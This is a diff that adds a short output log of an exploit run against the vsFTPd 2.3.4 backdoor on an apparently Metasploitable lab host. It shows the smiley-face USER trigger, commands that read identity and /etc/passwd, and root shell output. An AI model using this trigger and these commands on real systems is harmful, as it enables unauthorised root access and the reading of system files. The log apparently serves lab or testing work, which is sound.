@@ -1,0 +1,12 @@
+[*] connecting to 192.168.196.131:21
+[*] banner: 220 (vsFTPd 2.3.4)
+[*] sending b'USER test:)\r\n'
+[*] executing: id; uname -a; whoami; head -3 /etc/passwd
+[+] backdoor port 6200 is open
+[+] shell output:
+uid=0(root) gid=0(root)
+Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux
+root
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh
+bin:x:2:2:bin:/bin:/bin/sh
